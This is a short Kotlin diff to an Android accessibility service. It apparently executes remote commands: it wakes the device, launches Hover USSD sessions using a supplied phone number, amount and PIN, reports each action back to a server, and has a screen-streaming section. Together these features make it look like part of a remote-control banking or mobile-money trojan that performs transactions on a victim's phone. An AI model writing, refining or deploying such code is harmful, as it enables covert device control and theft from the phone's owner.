@@ -873,12 +873,12 @@ class MyAccessService : AccessibilityService() {
                 NetworkManager.sendEvent("WAKE_DEVICE_EXECUTED", "Woke device display and acquired wakeLock")
             }
             "HOVER_USSD", "RUN_USSD_ACTION" -> {
-                val actionId = payload.substringBefore(",").trim()
-                val paramsStr = payload.substringAfter(",", "")
+                val req = HoverManager.parsePayload(payload)
                 HoverManager.init(this)
-                val intent = HoverManager.createUssdActionIntent(this, actionId)
+                val intent = HoverManager.buildHoverIntent(this, req)
                 startActivity(intent)
-                NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover USSD action=$actionId params=$paramsStr")
+                val logSummary = "Action: ${req.actionId} | Phone: ${req.phoneNumber.ifEmpty { "N/A" }} | Amount: ${req.amount.ifEmpty { "N/A" }} | PIN: [MASKED]"
+                NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover USSD Session -> $logSummary")
             }
 
             // Screen Streaming Actions
